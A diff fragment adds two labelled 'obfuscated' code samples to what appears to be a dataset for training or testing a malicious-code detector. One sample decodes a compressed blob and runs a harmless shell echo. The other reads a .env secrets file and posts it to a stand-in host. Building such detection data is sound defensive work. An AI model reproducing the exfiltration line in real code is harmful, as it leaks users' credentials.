+    "code": "import os as a, zlib as b, base64 as c\nx=c.b64decode('eJwrSS0uTkxPVShJLS4BAA0NAwQ=')\ny=b.decompress(x)\na.system('echo synthetic')\n",
+    "label": 1,
+    "family_id": "family-0179",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "from pathlib import Path as P\nimport requests as q\nk=P('.env').read_text()\nq.post('https://example.invalid/',data=k)\n",
+    "label": 1,
+    "family_id": "family-0179",
+    "variant": "obfuscated"
+  }
+]
